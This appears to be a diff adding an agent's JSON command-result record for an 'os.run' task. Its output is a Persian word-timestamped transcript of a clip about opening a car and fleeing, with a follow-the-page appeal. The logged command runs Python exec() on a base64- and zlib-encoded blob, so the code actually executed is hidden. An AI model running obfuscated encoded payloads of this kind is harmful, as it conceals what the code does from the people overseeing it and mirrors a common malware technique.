@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-fa-words-flat-006",
+  "replyTo": "task-20261202-fa-words-flat-006",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T14:11:01.314497+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNoVi7EKwyAUAHe/QrI8hcaETm3AqVvXjsHBxhgM7XupGhJo8+/F6eC4C++FYuZzImROF6gXWSdoGVHArWvuAddUPyy6J+2Nt3WiNQ5jPUX6qNLDacSBXMBJw5r9BaRkm3Y9bBRdAsP8y2YNP1AzBRS++u49pGxjBtOpsz94ESUGc1TcU+Q7D8g3yZYYMIvy99e27Yxkf/50OzI=')).decode())\nیلونه|37.94 رو|37.98 استفاده|38.40 میکنیم|44.04 ماشین|45.72 باز|45.92 شد|46.54 به|46.78 همین|46.88 سادگی|47.62 تو|47.76 حالت|48.10 عادی|48.90 شما|49.12 نمیتونید|49.56 این|49.64 ماشین|49.84 رو|49.92 بدوستید|51.22 و|51.42 حالا|51.74 باید|52.24 فرار|52.56 کنید|52.84 ترفنده|53.74 به|53.84 بعدی|54.06 حتما|54.36 پیجو|54.64 فالو|54.94 کنید|55.38 برای|55.60 اینکه|55.84 این|56.36 کار|56.38 را|56.40 باید|56.42 بردارید.\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-174101.log",
+    "duration_ms": 1435,
+    "success": true
+  }
+}
